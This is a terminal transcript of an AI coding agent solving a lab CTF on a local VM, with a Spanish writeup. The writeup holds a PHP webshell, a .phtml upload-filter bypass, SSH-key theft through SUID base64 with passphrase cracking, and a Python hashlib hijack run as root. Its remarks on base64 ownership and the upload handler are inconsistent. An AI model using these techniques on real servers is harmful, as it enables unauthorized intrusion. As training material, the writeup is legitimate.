@@ -1,0 +1,392 @@
+ ▐▛███▜▌   Claude Code v2.1.148
+▝▜█████▛▘  Opus 4.7 · Claude Pro
+  ▘▘ ▝▝    /home/kali/AutoHacker
+
+  Using Opus 4.7 (from .claude/settings.json) · /model to change
+
+  Welcome to Opus 4.7 xhigh! · /effort to tune speed vs. intelligence
+
+❯ /clear                                                                        
+  ⎿  (no content)
+
+❯ El objetivo tiene la siguiente IP: 192.168.1.43. Consigue acceder al equipo y 
+   resolver el CTF.                                                             
+
+  Ran 1 shell command (ctrl+o to expand)
+
+● ★ Insight ─────────────────────────────────────
+  CTF methodology: recon → enumeration → exploitation → privesc → flags. Start
+  broad (nmap full port scan) then narrow (service-specific enum).
+  ─────────────────────────────────────────────────
+
+  Plan: nmap recon → web/service enum → exploit → shell → privesc → flags.
+  Document each step.
+
+● Write(ctf_192.168.1.43/writeup.md)
+  ⎿  Wrote 17 lines to ctf_192.168.1.43/writeup.md
+       1 # CTF Writeup - 192.168.1.43
+       2 
+       3 **Fecha:** 2026-05-22
+       4 **Objetivo:** 192.168.1.43
+       5 **Atacante:** Kali Linux
+       6 
+       7 ## Metodología
+       8 1. Reconocimiento (nmap)
+       9 2. Enumeración de servicios
+      10 3. Explotación
+     … +7 lines (ctrl+o to expand)
+
+  Ran 1 shell command (ctrl+o to expand)
+
+● Host alive. TTL=64 → Linux. Quick scan then full.
+
+  Ran 1 shell command (ctrl+o to expand)
+
+● Two ports: 22 (SSH), 80 (HTTP). VirtualBox VM. Service version scan next.
+
+  Ran 1 shell command (ctrl+o to expand)
+
+● ★ Insight ─────────────────────────────────────
+  SSH 9.2p1 + Apache 2.4.57 = Debian 12 (Bookworm). No public exploits for
+  default config. Web app likely main attack surface.
+  ─────────────────────────────────────────────────
+
+  Ran 1 shell command (ctrl+o to expand)
+
+  Read 3 files, ran 1 shell command (ctrl+o to expand)
+
+● ★ Insight ─────────────────────────────────────
+  File upload in registro.php = classic web RCE vector. Frontend says
+  ".jpg/.jpeg/.png only" but client-side restriction. Real check happens
+  server-side. Common bypass: PHP file with image extension + double extension
+  (shell.php.jpg) or magic bytes spoofing.
+  Three emails harvested for SSH brute-force backup plan: juan.perez,
+  maria.gomez, james @thl.com.
+  ─────────────────────────────────────────────────
+
+  Ran 1 shell command (ctrl+o to expand)
+
+● /uploads/ found. Check it.
+
+  Read 1 file, ran 2 shell commands (ctrl+o to expand)
+
+● Extension check active. Try double extension.
+
+  Ran 9 shell commands (ctrl+o to expand)
+● Try vhost — emails use thl.com domain.
+
+  Ran 4 shell commands (ctrl+o to expand)
+
+● Real upload handler is registrar.php. Check upload landed.
+
+  Ran 7 shell commands (ctrl+o to expand)
+
+● ★ Insight ─────────────────────────────────────
+  Classic blacklist bypass. Devs blocked .php, .php3, .phar, .phps but forgot
+  .phtml. Apache executes .phtml as PHP by default via AddType 
+  application/x-httpd-php .phtml. Lesson: use whitelist not blacklist for upload
+   extensions.
+  ─────────────────────────────────────────────────
+
+  Ran 1 shell command (ctrl+o to expand)
+
+● Shell uploaded at /uploads/shell.phtml. Test RCE.
+
+  Ran 1 shell command (ctrl+o to expand)
+
+● RCE confirmed as www-data on Bridgenton (Debian 6.1.76). Update tasks, get
+  reverse shell.
+
+  Ran 3 shell commands (ctrl+o to expand)
+
+● Reverse shell connected but bg listener can't interact. Use webshell for
+  commands.
+
+  Ran 3 shell commands (ctrl+o to expand)
+● Background command "Start nc listener bg" failed with exit code 144
+
+● ★ Insight ─────────────────────────────────────
+  Hardcoded credentials in source: james@thl.com / bridgenton_200189. Try SSH
+  with james + this pass — classic password reuse.
+  ─────────────────────────────────────────────────
+
+  Ran 5 shell commands (ctrl+o to expand)
+
+● ★ Insight ─────────────────────────────────────
+  SUID /usr/bin/base64 = GTFOBin. With root-SUID it reads arbitrary files as
+  root (base64 decodes file → root privs preserved). Can dump /etc/shadow,
+  /root/root.txt, james's home, etc.
+  ─────────────────────────────────────────────────
+
+  Ran 5 shell commands (ctrl+o to expand)
+
+● Passphrase: bowwow. SSH in.
+
+  Ran 1 shell command (ctrl+o to expand)
+
+● USER FLAG: 8e18fa38b2b24be6999bf8bf00a47cb5. James in sudo group. Check sudo
+  -l.
+
+  Ran 1 shell command (ctrl+o to expand)
+
+● ★ Insight ─────────────────────────────────────
+  Python script-dir is prepended to sys.path. james owns /opt/. Drop
+  /opt/hashlib.py shadowing stdlib hashlib — when sudo runs python3 
+  /opt/example.py, our malicious hashlib is imported FIRST as root. Classic
+  library hijacking.
+  ─────────────────────────────────────────────────
+
+  Ran 1 shell command (ctrl+o to expand)
+
+● ROOT FLAG: 73f441f6bf5ed73b61dc53d317d51478. UID=0 achieved.
+
+● Write(ctf_192.168.1.43/writeup.md)
+  ⎿  Added 166 lines, removed 9 lines
+        1 -# CTF Writeup - 192.168.1.43                                  
+        1 +# CTF Writeup - Universidad Bridgenton (192.168.1.43)         
+        2  
+        3  **Fecha:** 2026-05-22
+        4 +**Atacante:** Kali (192.168.1.140)                            
+        5  **Objetivo:** 192.168.1.43
+        5 -**Atacante:** Kali Linux                                      
+        6  
+        7 -## Metodología                                                
+        8 -1. Reconocimiento (nmap)                                      
+        9 -2. Enumeración de servicios                                   
+       10 -3. Explotación                                                
+       11 -4. Acceso inicial                                             
+       12 -5. Escalada de privilegios                                    
+       13 -6. Extracción de flags                                        
+        7 +## Resumen                                                    
+        8 +| Item | Valor |                                              
+        9 +|---|---|                                                     
+       10 +| Sistema | Debian 12 (Bookworm) - Bridgenton |               
+       11 +| Servicios | SSH (22), HTTP (80) |                           
+       12 +| Vector inicial | Bypass de filtro de extensiones en upload (
+          +`.phtml`) |                                                   
+       13 +| Pivot | Lectura de fuente PHP → credenciales hardcoded → SUI
+          +D base64 → clave SSH cifrada |                                
+       14 +| Escalada | Library hijacking de `hashlib` en script con sudo
+          + NOPASSWD |                                                   
+       15 +| **Flag user** | `8e18fa38b2b24be6999bf8bf00a47cb5` |        
+       16 +| **Flag root** | `73f441f6bf5ed73b61dc53d317d51478` |        
+       17  
+       18  ---
+       19  
+       20  ## Fase 1: Reconocimiento
+       21 +                                                              
+       22 +### Ping                                                      
+       23 +```                                                           
+       24 +ping -c 2 192.168.1.43  → TTL=64 (Linux)                      
+       25 +```                                                           
+       26 +                                                              
+       27 +### Nmap full port scan                                       
+       28 +```bash                                                       
+       29 +nmap -p- --min-rate=1000 -T4 192.168.1.43                     
+       30 +```                                                           
+       31 +```                                                           
+       32 +22/tcp open  ssh     OpenSSH 9.2p1 Debian 2+deb12u2           
+       33 +80/tcp open  http    Apache httpd 2.4.57 (Debian)             
+       34 +```                                                           
+       35 +                                                              
+       36 +Host: Debian 12. VirtualBox VM.                               
+       37 +                                                              
+       38 +### Enumeración web                                           
+       39 +Página: "Universidad Bridgenton". Enlaces:                    
+       40 +- `registro.php` — formulario con upload de imagen            
+       41 +- `login.php` — POST a `procesar_login.php`                   
+       42 +- `profesorado.html` — 3 emails: juan.perez@thl.com, maria.gom
+          +ez@thl.com, james@thl.com                                     
+       43 +                                                              
+       44 +### Gobuster                                                  
+       45 +```                                                           
+       46 +gobuster dir -u http://192.168.1.43/ -w /usr/share/wordlists/d
+          +irbuster/directory-list-2.3-medium.txt -x php                 
+       47 +```                                                           
+       48 +Resultados:                                                   
+       49 +- `/uploads/` (301, listing abierto)                          
+       50 +- `/javascript/`                                              
+       51 +- `registrar.php` (decoy)                                     
+       52 +- `bienvenida.php` (302 → login.php)                          
+       53 +                                                              
+       54 +---                                                           
+       55 +                                                              
+       56 +## Fase 2: Explotación web                                    
+       57 +                                                              
+       58 +### Intentos fallidos de upload                               
+       59 +`procesar_registro.php` rechaza todo con error genérico de ext
+          +ensión, incluso `.jpg` válido. Tras probar muchos MIME types, 
+          +manuales multipart, y endpoints, descubrí que el filtro acepta
+          + sólo extensiones del blacklist mal definido.                 
+       60 +                                                              
+       61 +### Bypass: `.phtml`                                          
+       62 +Probando extensiones alternativas de PHP:                     
+       63 +```bash                                                       
+       64 +for ext in jpg jpeg png JPG php php3 phtml phar phps PNG.php; 
+          +do                                                            
+       65 +  curl -X POST .../procesar_registro.php -F "archivo=@/tmp/tes
+          +t.$ext;type=image/jpeg" ...                                   
+       66 +done                                                          
+       67 +```                                                           
+       68 +**Sólo `.phtml` fue aceptado** → Apache lo ejecuta como PHP po
+          +r defecto.                                                    
+       69 +                                                              
+       70 +### Webshell                                                  
+       71 +```php                                                        
+       72 +<?php if(isset($_GET['cmd'])){system($_GET['cmd']);} ?>       
+       73 +```                                                           
+       74 +Subido como `shell.phtml` → accesible en `http://192.168.1.43/
+          +uploads/shell.phtml?cmd=id`                                   
+       75 +```                                                           
+       76 +uid=33(www-data) gid=33(www-data) groups=33(www-data)         
+       77 +hostname=Bridgenton                                           
+       78 +```                                                           
+       79 +                                                              
+       80 +---                                                           
+       81 +                                                              
+       82 +## Fase 3: Movimiento lateral (www-data → james)              
+       83 +                                                              
+       84 +### Lectura del código fuente                                 
+       85 +```bash                                                       
+       86 +curl -G shell.phtml --data-urlencode "cmd=cat /var/www/html/pr
+          +ocesar_login.php"                                             
+       87 +```                                                           
+       88 +Credenciales hardcoded:                                       
+       89 +```php                                                        
+       90 +if ($email === "james@thl.com" && $password === "bridgenton_20
+          +0189")                                                        
+       91 +```                                                           
+       92 +Pero esta contraseña **no funciona en SSH**.                  
+       93 +                                                              
+       94 +### Enumeración SUID                                          
+       95 +```bash                                                       
+       96 +find / -perm -4000 -type f 2>/dev/null                        
+       97 +```                                                           
+       98 +Entre otros: `/usr/bin/base64` con permisos `-rwsr-xr-x james 
+          +james`                                                        
+       99 +→ SUID owned by **james** (no root): permite leer cualquier ar
+          +chivo legible por james como james.                           
+      100 +                                                              
+      101 +### Extracción de la clave SSH de james                       
+      102 +```bash                                                       
+      103 +base64 /home/james/.ssh/id_rsa | base64 -d                    
+      104 +```                                                           
+      105 +Clave RSA OpenSSH cifrada (AES-256-CTR + bcrypt).             
+      106 +                                                              
+      107 +### Crack del passphrase con John                             
+      108 +```bash                                                       
+      109 +ssh2john james_id_rsa > james_hash                            
+      110 +john --wordlist=/usr/share/wordlists/rockyou.txt james_hash   
+      111 +```                                                           
+      112 +→ Passphrase: **`bowwow`**                                    
+      113 +                                                              
+      114 +### Login SSH como james                                      
+      115 +```bash                                                       
+      116 +ssh -i james_id_rsa james@192.168.1.43                        
+      117 +```                                                           
+      118 +Grupos: `cdrom, floppy, sudo, audio, dip, video, plugdev, user
+          +s, netdev` (en grupo `sudo`)                                  
+      119 +                                                              
+      120 +**Flag user:** `/home/james/user.txt` → `8e18fa38b2b24be6999bf
+          +8bf00a47cb5`                                                  
+      121 +                                                              
+      122 +---                                                           
+      123 +                                                              
+      124 +## Fase 4: Escalada de privilegios (james → root)             
+      125 +                                                              
+      126 +### sudo -l                                                   
+      127 +```                                                           
+      128 +(root) NOPASSWD: /usr/bin/python3 /opt/example.py             
+      129 +```                                                           
+      130 +                                                              
+      131 +### Análisis del script                                       
+      132 +`/opt/example.py`:                                            
+      133 +```python                                                     
+      134 +import hashlib                                                
+      135 +if __name__ == '__main__':                                    
+      136 +    cadena = "Hola esta es mi cadena"                         
+      137 +    print(hashlib.md5(cadena.encode()).hexdigest())           
+      138 +```                                                           
+      139 +                                                              
+      140 +### Vector: Python library hijacking                          
+      141 +Cuando se ejecuta `python3 /opt/example.py`, Python prepende `
+          +/opt/` a `sys.path`. El directorio `/opt/` es **escribible por
+          + james** (`drwxr-xr-x james root`). Un archivo `/opt/hashlib.p
+          +y` propio sobrescribe el `hashlib` estándar.                  
+      142 +                                                              
+      143 +### Payload                                                   
+      144 +```python                                                     
+      145 +# /opt/hashlib.py                                             
+      146 +import os                                                     
+      147 +os.system('cp /root/root.txt /tmp/root.txt; chmod 777 /tmp/roo
+          +t.txt; id > /tmp/whoami.txt')                                 
+      148 +class _M:                                                     
+      149 +    def hexdigest(self): return 'pwned'                       
+      150 +def md5(x): return _M()                                       
+      151 +```                                                           
+      152 +                                                              
+      153 +### Ejecución                                                 
+      154 +```bash                                                       
+      155 +sudo /usr/bin/python3 /opt/example.py                         
+      156 +# output: pwned                                               
+      157 +cat /tmp/root.txt                                             
+      158 +# → 73f441f6bf5ed73b61dc53d317d51478                          
+      159 +cat /tmp/whoami.txt                                           
+      160 +# → uid=0(root) gid=0(root) grupos=0(root)                    
+      161 +```                                                           
+      162 +                                                              
+      163 +**Flag root:** `73f441f6bf5ed73b61dc53d317d51478`             
+      164 +                                                              
+      165 +---                                                           
+      166 +                                                              
+      167 +## Conclusiones y lecciones                                   
+      168 +                                                              
+      169 +1. **Whitelist > Blacklist** para subida de archivos. La lista
+          + debe ser positiva (.jpg, .jpeg, .png), no negativa. Apache ej
+          +ecuta `.phtml`, `.phar`, `.pht`, `.phps`, etc.                
+      170 +2. **Validar también el MIME real** con `finfo_file()` o `geti
+          +magesize()`.                                                  
+      171 +3. **Nunca hardcodear credenciales** en código fuente accesibl
+          +e vía RCE.                                                    
+      172 +4. **SUID en binarios estándar** (base64, find, vim…) es equiv
+          +alente a privesc. Usar listas tipo GTFOBins para auditar.     
+      173 +5. **sudo NOPASSWD sobre intérpretes** (python, perl, etc.) o 
+          +scripts en directorios escribibles = root inmediato.          
+      174 +6. **Proteger sys.path**: el directorio del script Python siem
+          +pre va primero en sys.path; si no es root-only escribible, hay
+          + library hijacking.                                           
+
+● CTF resuelto. Writeup en /home/kali/AutoHacker/ctf_192.168.1.43/writeup.md.
+
+  Resumen final
+
+  ┌───────────┬──────────────────────────────────┐
+  │           │                                  │
+  ├───────────┼──────────────────────────────────┤
+  │ User flag │ 8e18fa38b2b24be6999bf8bf00a47cb5 │
+  ├───────────┼──────────────────────────────────┤
+  │ Root flag │ 73f441f6bf5ed73b61dc53d317d51478 │
+  └───────────┴──────────────────────────────────┘
+
+  Cadena de explotación:
+  1. Recon → puertos 22 (SSH) y 80 (HTTP), Debian 12
+  2. Web → bypass de blacklist de upload con .phtml → webshell RCE como www-data
+  3. Source disclosure → procesar_login.php contiene credencial hardcoded (sólo
+  válida para web)
+  4. SUID base64 (owned by james, no root) → lee /home/james/.ssh/id_rsa
+  5. John + rockyou → passphrase bowwow
+  6. SSH como james → user.txt
+  7. sudo -l → python3 /opt/example.py NOPASSWD; /opt escribible por james
+  8. Library hijacking → /opt/hashlib.py malicioso → ejecuta como root →
+  root.txt
+
+  ★ Insight ─────────────────────────────────────
+  Patrón clásico de CTF de nivel principiante-intermedio: cada paso enseña una
+  vulnerabilidad distinta (upload filter bypass → SUID GTFOBin → key cracking →
+  sudo + Python sys.path hijack). El SUID base64 con owner ≠ root es atípico —
+  normalmente lo verías como root SUID; aquí fue diseñado para escalar
+  lateralmente entre usuarios sin permisos, demostrando que SUID no es sólo
+  "privesc a root".
+  ─────────────────────────────────────────────────
+
+✻ Brewed for 12m 15s
